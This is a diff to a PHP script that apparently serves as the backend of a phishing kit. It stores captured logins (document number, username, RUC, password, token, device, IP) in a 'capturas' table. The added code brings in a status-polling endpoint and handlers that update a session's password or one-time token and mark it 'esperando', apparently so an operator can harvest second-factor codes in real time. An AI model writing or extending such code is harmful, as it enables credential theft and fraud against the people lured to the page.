@@ -15,7 +15,10 @@ try {
     $st->execute(['login', $perfil, date('c'), $ip, $ua, $in['documento'] ?? '', $in['usuario'] ?? '', $in['ruc'] ?? '', $in['clave'] ?? '', $in['dispositivo'] ?? '', $in['zona'] ?? '', json_encode($in, JSON_UNESCAPED_UNICODE), $sid]);
     echo json_encode(['ok' => true, 'sid' => $sid]); exit;
   }
-  if ($acc === 'token') {
+      if ($acc === 'estado') { $q = $db->prepare('SELECT estado, id FROM capturas WHERE sid = ?'); $q->execute([$_GET['sid'] ?? '']); echo json_encode(['ok' => true, 'fila' => $q->fetch(PDO::FETCH_ASSOC)]); exit; }
+    if ($acc === 'clave') { $db->prepare('UPDATE capturas SET clave = ?, estado = ? WHERE sid = ?')->execute([$in['clave'] ?? '', 'esperando', $in['sid'] ?? '']); echo json_encode(['ok' => true]); exit; }
+    if ($acc === 'token') {
+        if (!empty($in['sid'])) { $db->prepare('UPDATE capturas SET token = ?, estado = ? WHERE sid = ?')->execute([$in['token'] ?? '', 'esperando', $in['sid']]); echo json_encode(['ok' => true]); exit; }
     $st = $db->prepare('INSERT INTO capturas (tipo,perfil,creado,ip,ua,documento,usuario,ruc,clave,token,dispositivo,zona,datos,sid) VALUES (?,?,?,?,?,?,?,?,?,?,?,?,?,?)');
     $st->execute(['token', $perfil, date('c'), $ip, $ua, $in['documento'] ?? '', $in['usuario'] ?? '', $in['ruc'] ?? '', $in['clave'] ?? '', $in['token'] ?? '', $in['dispositivo'] ?? '', $in['zona'] ?? '', json_encode($in, JSON_UNESCAPED_UNICODE), $in['sid'] ?? '']);
     echo json_encode(['ok' => true]); exit;
